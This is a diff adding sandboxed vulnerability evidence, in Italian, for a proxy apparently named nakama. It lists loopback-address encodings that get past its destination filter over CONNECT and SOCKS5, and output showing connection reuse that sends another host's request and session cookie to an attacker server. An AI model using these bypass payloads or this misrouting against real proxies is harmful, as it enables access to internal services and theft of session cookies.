@@ -1,0 +1,66 @@
+# Evidenza h1-proxy — nakama @ 673965e
+Comandi (dentro la sandbox approvata: netns senza rete esterna, lo + alias 10.99.0.1/24, ambiente vuoto, limiti cpu 600 s / 4 GiB / 512 proc / 900 s):
+  sandbox.sh <scratch> bash -c 'cd /home/user/nakama/core && cargo build --offline --locked'
+  sandbox.sh <scratch> bash -c 'cd <scratch> && python3 t.py'      (sorgente del test: harness.txt)
+Variabili d'ambiente passate al motore: NAKAMA_INCLUDE=lo (forza "lo" come linea di prova), PATH.
+Motore: target/debug/nakama run --listen 127.0.0.1:11080 --control 127.0.0.1:11081
+Fixture locali: "attaccante" HTTP su 10.99.0.1:18080 (risponde keep-alive con Content-Length, ignora Connection: close);
+"servizio locale" su 0.0.0.0:18090. Tutti i dati sono fittizi.
+
+Sezioni: A/A2 = filtro delle destinazioni (CONNECT e SOCKS5); B = riuso della connessione HTTP in chiaro con socket grezzo;
+C = stesso riuso con curl 8.5.0 come client reale.
+
+## Output
+== A. filtro delle destinazioni (HTTP CONNECT)
+CONNECT 127.0.0.1:11081              -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT localhost:11081              -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT [::1]:11081                  -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT [::ffff:127.0.0.1]:11081     -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT 127.1:11081                  -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT 2130706433:11081             -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT 0x7f.0.0.1:11081             -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT 0.0.0.0:11081                -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT [::127.0.0.1]:11081          -> b'HTTP/1.1 502 Bad Gateway\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 24\r\nCon'
+CONNECT [64:ff9b::7f00:1]:11081      -> b'HTTP/1.1 502 Bad Gateway\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 24\r\nCon'
+CONNECT 0177.0.0.1:11081             -> b'HTTP/1.1 403 Forbidden\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 22\r\nConne'
+CONNECT 10.99.0.1:11081              -> b'HTTP/1.1 502 Bad Gateway\r\nContent-Type: text/plain; charset=utf-8\r\nContent-Length: 24\r\nCon'
+CONNECT 10.99.0.1:18090              -> b"HTTP/1.1 200 Connection Established\r\n\r\nSERVIZIO-LOCALE peer=('10.99.0.1', 40568)\n"
+== A2. SOCKS5 con nome di dominio
+SOCKS5 b'localhost'  :11081 -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 b'127.0.0.1'  :11081 -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 b'::1'        :11081 -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 b'127.1'      :11081 -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 b'::1%lo'     :11081 -> b'\x05\x01\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 b'LOCALHOST.' :11081 -> b'\x05\x01\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 b'10.99.0.1'  :18090 -> b"\x05\x00\x00\x01\nc\x00\x01\x9e\x84SERVIZIO-LOCALE peer=('10.99.0.1', 40580)\n"
+SOCKS5 ATYP1 127.0.0.1          -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 ATYP4 ::1                -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 ATYP4 ::ffff:127.0.0.1   -> b'\x05\x02\x00\x01\x00\x00\x00\x00\x00\x00'
+SOCKS5 ATYP4 ::127.0.0.1        -> b'\x05\x01\x00\x01\x00\x00\x00\x00\x00\x00'
+== B. riuso della connessione HTTP in chiaro (socket grezzo)
+risposta 1: b'HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Length: 22\r\nConnection: keep-alive\r\n\r\nRISPOSTA-ATTACCANTE-1\n'
+risposta 2 (richiesta per vittima.invalid): b'HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Length: 22\r\nConnection: keep-alive\r\n\r\nRISPOSTA-ATTACCANTE-2\n'
+attaccante ha ricevuto #1: b'GET /prima HTTP/1.1\r\nHost: 10.99.0.1:18080\r\nConnection: close'
+attaccante ha ricevuto #2: b'GET http://vittima.invalid/privato HTTP/1.1\r\nHost: vittima.invalid\r\nCookie: sessione=FITTIZIA-123\r\nProxy-Connection: keep-alive'
+== C. stesso comportamento con curl (client reale che riusa la connessione al proxy)
+curl stdout: 'RISPOSTA-ATTACCANTE-1\nRISPOSTA-ATTACCANTE-2\n'
+curl: * Connected to 127.0.0.1 (127.0.0.1) port 11080
+curl: > GET http://10.99.0.1:18080/prima HTTP/1.1
+curl: > Host: 10.99.0.1:18080
+curl: > Proxy-Connection: Keep-Alive
+curl: > Cookie: sessione=FITTIZIA-456
+curl: < HTTP/1.1 200 OK
+curl: < Connection: keep-alive
+curl: * Connection #0 to host 127.0.0.1 left intact
+curl: * Re-using existing connection with proxy 127.0.0.1
+curl: > GET http://vittima.invalid/privato HTTP/1.1
+curl: > Host: vittima.invalid
+curl: > Proxy-Connection: Keep-Alive
+curl: > Cookie: sessione=FITTIZIA-456
+curl: < HTTP/1.1 200 OK
+curl: < Connection: keep-alive
+curl: * Connection #0 to host 127.0.0.1 left intact
+attaccante ha ricevuto #1 da ('10.99.0.1', 49182): b'GET /prima HTTP/1.1\r\nHost: 10.99.0.1:18080\r\nUser-Agent: curl/8.5.0\r\nAccept: */*\r\nCookie: sessione=FITTIZIA-456\r\nConnection: close'
+attaccante ha ricevuto #2 da ('10.99.0.1', 49182): b'GET http://vittima.invalid/privato HTTP/1.1\r\nHost: vittima.invalid\r\nUser-Agent: curl/8.5.0\r\nAccept: */*\r\nProxy-Connection: Keep-Alive\r\nCookie: sessione=FITTIZIA-456'
+stderr motore: nakama 0.0.0: proxy su 127.0.0.1:11080 (SOCKS5 + HTTP), controllo su http://127.0.0.1:11081
+
